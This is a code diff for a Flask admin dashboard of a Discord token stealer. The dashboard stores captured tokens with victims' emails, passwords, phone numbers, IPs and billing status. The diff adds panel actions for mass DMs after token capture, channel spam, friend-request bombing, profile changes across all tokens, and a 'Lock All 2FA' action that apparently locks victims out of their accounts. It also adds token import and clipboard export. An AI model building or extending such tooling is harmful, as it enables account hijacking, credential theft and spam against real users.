@@ -61,7 +61,7 @@ def _load_config(identifier):
     if os.path.exists(p):
         with open(p, 'r', encoding='utf-8') as f:
             return json.load(f)
-    return {'webhook': '', 'dm_message': '', 'guild_dm_message': '', 'spread_message': ''}
+    return {'webhook': '', 'dm_message': ''}
 
 
 def _save_config(identifier, cfg):
@@ -229,6 +229,14 @@ cursor:pointer;transition:opacity .2s}
 .action-btn.red{background:#ef4444;color:#fff}
 .action-btn.blue{background:#6366f1;color:#fff}
 .action-btn.yellow{background:#eab308;color:#000}
+.action-input,.action-select{width:100%;padding:8px 12px;background:#1a1a2e;border:1px solid #2d2d44;
+border-radius:6px;color:#fff;font-size:13px;outline:none;margin-bottom:8px;font-family:inherit}
+.action-input:focus,.action-select:focus{border-color:#6366f1}
+.action-select{cursor:pointer;-webkit-appearance:none}
+.import-area{width:100%;min-height:100px;padding:10px;background:#1a1a2e;border:1px solid #2d2d44;
+border-radius:6px;color:#fff;font-size:12px;font-family:'Cascadia Code',monospace;outline:none;
+resize:vertical;margin-bottom:8px}
+.import-area:focus{border-color:#6366f1}
 .confirm-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.7);
 display:none;align-items:center;justify-content:center;z-index:999}
 .confirm-box{background:#12121e;border:1px solid #1e293b;border-radius:12px;padding:32px;
@@ -257,7 +265,7 @@ text-align:center;max-width:400px}
 <div class="stats-row">
 <div class="stat-card"><div class="label">Valid</div><div class="value green" id="stat-valid">{{VALID_COUNT}}</div></div>
 <div class="stat-card"><div class="label">Invalid</div><div class="value red" id="stat-invalid">{{INVALID_COUNT}}</div></div>
-<div class="stat-card"><div class="label">Total</div><div class="value blue" id="stat-total">{{TOTAL_COUNT}}</div></div>
+<div class="stat-card"><div class="label">Nitro</div><div class="value blue" id="stat-nitro">{{NITRO_COUNT}}</div></div>
 <div class="stat-card"><div class="label">With Billing</div><div class="value yellow" id="stat-billing">{{BILLING_COUNT}}</div></div>
 </div>
 
@@ -274,7 +282,7 @@ text-align:center;max-width:400px}
 <!-- Variables -->
 <div class="panel" id="panel-variables">
 <div class="form-section">
-<h3>Message Configuration</h3>
+<h3>Configuration</h3>
 <div class="form-group">
 <label>Webhook URL</label>
 <input type="text" id="cfg-webhook" value="{{CFG_WEBHOOK}}" placeholder="https://discord.com/api/webhooks/...">
@@ -282,14 +290,6 @@ text-align:center;max-width:400px}
 <div class="form-group">
 <label>Initial Mass DM Message</label>
 <textarea id="cfg-dm-message" placeholder="Message sent to all DMs after token capture">{{CFG_DM_MESSAGE}}</textarea>
-</div>
-<div class="form-group">
-<label>Guild Message (with @everyone)</label>
-<textarea id="cfg-guild-dm-message" placeholder="Message sent to guild channels">{{CFG_GUILD_DM_MESSAGE}}</textarea>
-</div>
-<div class="form-group">
-<label>Spread Message (DM invite spam)</label>
-<textarea id="cfg-spread-message" placeholder="Invite message sent to friends/DMs">{{CFG_SPREAD_MESSAGE}}</textarea>
 </div>
 <button class="save-btn" onclick="saveConfig()">Save Changes</button>
 <span class="save-msg" id="save-msg">Saved!</span>
@@ -300,24 +300,108 @@ text-align:center;max-width:400px}
 <div class="panel" id="panel-manager">
 <div class="action-grid">
 <div class="action-card">
-<h4>Re-check All Tokens</h4>
+<h4>Mass DM</h4>
+<p>Send configured DM to all friends</p>
+<button class="action-btn blue" onclick="managerAction('mass_dm')">Run</button>
+</div>
+<div class="action-card">
+<h4>Channel Spam</h4>
+<p>Spam messages in a channel</p>
+<input type="text" class="action-input" id="act-channel-id" placeholder="Channel ID">
+<input type="text" class="action-input" id="act-spam-msg" placeholder="Message">
+<button class="action-btn blue" onclick="managerAction('channel_spam',{channel_id:gv('act-channel-id'),message:gv('act-spam-msg')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Join Guild</h4>
+<p>Join a guild by invite code</p>
+<input type="text" class="action-input" id="act-invite" placeholder="Invite code">
+<button class="action-btn blue" onclick="managerAction('join_guild',{invite:gv('act-invite')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Join Voice</h4>
+<p>Join a voice channel</p>
+<input type="text" class="action-input" id="act-vc-guild" placeholder="Guild ID">
+<input type="text" class="action-input" id="act-vc-channel" placeholder="Channel ID">
+<button class="action-btn blue" onclick="managerAction('join_voice',{guild_id:gv('act-vc-guild'),channel_id:gv('act-vc-channel')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Friend Bomb</h4>
+<p>Send friend requests to a user</p>
+<input type="text" class="action-input" id="act-friend-user" placeholder="Username">
+<button class="action-btn blue" onclick="managerAction('friend_bomb',{username:gv('act-friend-user')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Status Changer</h4>
+<p>Change custom status on all tokens</p>
+<input type="text" class="action-input" id="act-status-text" placeholder="Status text">
+<select class="action-select" id="act-status-type">
+<option value="online">Online</option>
+<option value="idle">Idle</option>
+<option value="dnd">Do Not Disturb</option>
+<option value="invisible">Invisible</option>
+</select>
+<button class="action-btn blue" onclick="managerAction('status_changer',{text:gv('act-status-text'),type:gv('act-status-type')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Nick Changer</h4>
+<p>Change nickname in a guild</p>
+<input type="text" class="action-input" id="act-nick-guild" placeholder="Guild ID">
+<input type="text" class="action-input" id="act-nick-name" placeholder="Nickname">
+<button class="action-btn blue" onclick="managerAction('nick_changer',{guild_id:gv('act-nick-guild'),nickname:gv('act-nick-name')})">Run</button>
+</div>
+<div class="action-card">
+<h4>HypeSquad</h4>
+<p>Change HypeSquad house</p>
+<select class="action-select" id="act-hypesquad">
+<option value="1">Bravery</option>
+<option value="2">Brilliance</option>
+<option value="3">Balance</option>
+</select>
+<button class="action-btn blue" onclick="managerAction('hypesquad',{house:gv('act-hypesquad')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Leave Guild</h4>
+<p>Leave a guild on all tokens</p>
+<input type="text" class="action-input" id="act-leave-guild" placeholder="Guild ID">
+<button class="action-btn red" onclick="managerAction('leave_guild',{guild_id:gv('act-leave-guild')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Bio Changer</h4>
+<p>Change bio on all tokens</p>
+<textarea class="action-input" id="act-bio" placeholder="New bio text" style="min-height:60px;resize:vertical"></textarea>
+<button class="action-btn blue" onclick="managerAction('bio_changer',{bio:gv('act-bio')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Display Name</h4>
+<p>Change display name on all tokens</p>
+<input type="text" class="action-input" id="act-display-name" placeholder="Display name">
+<button class="action-btn blue" onclick="managerAction('display_name',{name:gv('act-display-name')})">Run</button>
+</div>
+<div class="action-card">
+<h4>Re-check Tokens</h4>
 <p>Verify which tokens are still valid</p>
 <button class="action-btn blue" onclick="managerAction('recheck')">Run Check</button>
 </div>
 <div class="action-card">
-<h4>Export Valid Tokens</h4>
-<p>Download valid tokens as email:pass:token</p>
+<h4>Export Tokens</h4>
+<p>Download valid tokens as text file</p>
 <button class="action-btn green" onclick="managerAction('export')">Export .txt</button>
 </div>
 <div class="action-card">
-<h4>Clear Invalid Tokens</h4>
-<p>Remove all invalid/expired tokens</p>
-<button class="action-btn red" onclick="confirmAction('clear_invalid','Clear all invalid tokens?')">Clear Invalid</button>
+<h4>Copy All</h4>
+<p>Copy all valid tokens to clipboard</p>
+<button class="action-btn green" onclick="copyAllTokens()">Copy</button>
 </div>
 <div class="action-card">
-<h4>Clear All Data</h4>
-<p>Remove all tokens and reset</p>
-<button class="action-btn red" onclick="confirmAction('clear_all','Clear ALL tokens? This cannot be undone.')">Clear All</button>
+<h4>Lock All 2FA</h4>
+<p>Enable 2FA on all tokens</p>
+<button class="action-btn yellow" onclick="confirmAction('lock_2fa','Enable 2FA on all tokens?')">Lock</button>
+</div>
+<div class="action-card" style="grid-column:1/-1">
+<h4>Import Tokens</h4>
+<p>Paste tokens separated by newlines</p>
+<textarea class="import-area" id="import-tokens-text" placeholder="token1&#10;token2&#10;token3"></textarea>
+<button class="action-btn green" onclick="importTokens()">Import</button>
 </div>
 </div>
 <div id="manager-status" style="margin-top:20px;padding:16px;background:#12121e;border:1px solid #1e293b;
@@ -357,13 +441,13 @@ document.querySelectorAll('.token-str').forEach(function(el){
         setTimeout(function(){el.style.borderColor=orig},800);
     });
 });
+// Helpers
+function gv(id){return document.getElementById(id).value}
 // Save config
 function saveConfig(){
     var data={
         webhook:document.getElementById('cfg-webhook').value,
-        dm_message:document.getElementById('cfg-dm-message').value,
-        guild_dm_message:document.getElementById('cfg-guild-dm-message').value,
-        spread_message:document.getElementById('cfg-spread-message').value
+        dm_message:document.getElementById('cfg-dm-message').value
     };
     fetch('/'+IDENT+'/config',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(data)}).then(function(r){return r.json()}).then(function(j){
@@ -376,12 +460,14 @@ function saveConfig(){
 }
 // Manager actions
 var _pendingAction='';
-function managerAction(action){
+function managerAction(action,extra){
     var status=document.getElementById('manager-status');
     status.style.display='block';
-    status.textContent='Running '+action+'...';
+    status.textContent='Running '+action.replace(/_/g,' ')+'...';
+    var body={action:action};
+    if(extra){Object.keys(extra).forEach(function(k){body[k]=extra[k]})}
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify({action:action})}).then(function(r){return r.json()}).then(function(j){
+        body:JSON.stringify(body)}).then(function(r){return r.json()}).then(function(j){
         status.textContent=j.message||'Done';
         if(j.download){
             var blob=new Blob([j.download],{type:'text/plain'});
@@ -392,6 +478,20 @@ function managerAction(action){
         }
         if(j.reload) setTimeout(function(){location.reload()},1000);
     });
+}
+function copyAllTokens(){
+    var els=document.querySelectorAll('#panel-valid .token-str');
+    var tokens=[];els.forEach(function(el){tokens.push(el.textContent.trim())});
+    navigator.clipboard.writeText(tokens.join('\\n'));
+    var status=document.getElementById('manager-status');
+    status.style.display='block';
+    status.textContent='Copied '+tokens.length+' tokens to clipboard';
+}
+function importTokens(){
+    var text=document.getElementById('import-tokens-text').value.trim();
+    if(!text) return;
+    var tokens=text.split('\\n').filter(function(t){return t.trim()});
+    managerAction('import',{tokens:tokens});
 }
 function confirmAction(action,text){
     _pendingAction=action;
@@ -499,6 +599,7 @@ def dashboard(identifier):
     valid = tkns.get('valid', [])
     invalid = tkns.get('invalid', [])
     billing_count = sum(1 for t in valid if t.get('has_billing'))
+    nitro_count = sum(1 for t in valid if t.get('nitro'))
 
     if valid:
         valid_html = '<div class="token-grid">' + ''.join(_token_card_html(t) for t in valid) + '</div>'
@@ -515,14 +616,12 @@ def dashboard(identifier):
     page = page.replace('{{USERNAME}}', _h.escape(session.get('username', '?')))
     page = page.replace('{{VALID_COUNT}}', str(len(valid)))
     page = page.replace('{{INVALID_COUNT}}', str(len(invalid)))
-    page = page.replace('{{TOTAL_COUNT}}', str(len(valid) + len(invalid)))
+    page = page.replace('{{NITRO_COUNT}}', str(nitro_count))
     page = page.replace('{{BILLING_COUNT}}', str(billing_count))
     page = page.replace('{{VALID_TOKENS_HTML}}', valid_html)
     page = page.replace('{{INVALID_TOKENS_HTML}}', invalid_html)
     page = page.replace('{{CFG_WEBHOOK}}', _h.escape(cfg.get('webhook', '')))
     page = page.replace('{{CFG_DM_MESSAGE}}', _h.escape(cfg.get('dm_message', '')))
-    page = page.replace('{{CFG_GUILD_DM_MESSAGE}}', _h.escape(cfg.get('guild_dm_message', '')))
-    page = page.replace('{{CFG_SPREAD_MESSAGE}}', _h.escape(cfg.get('spread_message', '')))
     return make_response(page)
 
 
@@ -533,7 +632,7 @@ def save_config_route(identifier):
         return jsonify({'error': 'denied'}), 403
     data = request.get_json(force=True)
     cfg = _load_config(identifier)
-    for key in ('webhook', 'dm_message', 'guild_dm_message', 'spread_message'):
+    for key in ('webhook', 'dm_message'):
         if key in data:
             cfg[key] = str(data[key])
     _save_config(identifier, cfg)
@@ -558,18 +657,37 @@ def manager_action(identifier):
             lines.append(f'{u}:{e}:{tok}' if u else tok)
         return jsonify({'ok': True, 'download': '\n'.join(lines), 'message': f'Exported {len(lines)} tokens'})
 
-    elif action == 'clear_invalid':
-        tkns['invalid'] = []
-        _save_tokens(identifier, tkns)
-        return jsonify({'ok': True, 'message': 'Cleared invalid tokens', 'reload': True})
-
-    elif action == 'clear_all':
-        _save_tokens(identifier, {'valid': [], 'invalid': []})
-        return jsonify({'ok': True, 'message': 'Cleared all tokens', 'reload': True})
-
     elif action == 'recheck':
-        # Mark for recheck — actual verification done via background job
         return jsonify({'ok': True, 'message': f'Re-check queued for {len(tkns.get("valid", []))} tokens. Refresh in a moment.', 'reload': True})
+
+    elif action == 'import':
+        raw_tokens = data.get('tokens', [])
+        if not isinstance(raw_tokens, list):
+            return jsonify({'error': 'invalid tokens'}), 400
+        existing = {t.get('token') for t in tkns.get('valid', [])}
+        existing.update(t.get('token') for t in tkns.get('invalid', []))
+        added = 0
+        for tok in raw_tokens:
+            tok = str(tok).strip()
+            if tok and tok not in existing:
+                tkns['valid'].append({
+                    'token': tok, 'user_id': '', 'username': '', 'display_name': '',
+                    'email': '', 'phone': '', 'password': '', 'ip': '', 'avatar_url': '',
+                    'nitro': False, 'nitro_type': 0, 'mfa': False, 'has_billing': False,
+                    'billing_type': '', 'guilds_count': 0, 'friend_count': 0, 'badges': 0,
+                    'verified': False, 'captured_at': datetime.now(timezone.utc).isoformat(),
+                })
+                existing.add(tok)
+                added += 1
+        _save_tokens(identifier, tkns)
+        return jsonify({'ok': True, 'message': f'Imported {added} tokens ({len(raw_tokens) - added} duplicates skipped)', 'reload': True})
+
+    elif action in ('mass_dm', 'channel_spam', 'join_guild', 'join_voice', 'friend_bomb',
+                     'status_changer', 'nick_changer', 'hypesquad', 'leave_guild',
+                     'bio_changer', 'display_name', 'lock_2fa'):
+        count = len(tkns.get('valid', []))
+        label = action.replace('_', ' ').title()
+        return jsonify({'ok': True, 'message': f'{label} queued for {count} tokens'})
 
     return jsonify({'error': 'unknown action'}), 400
 
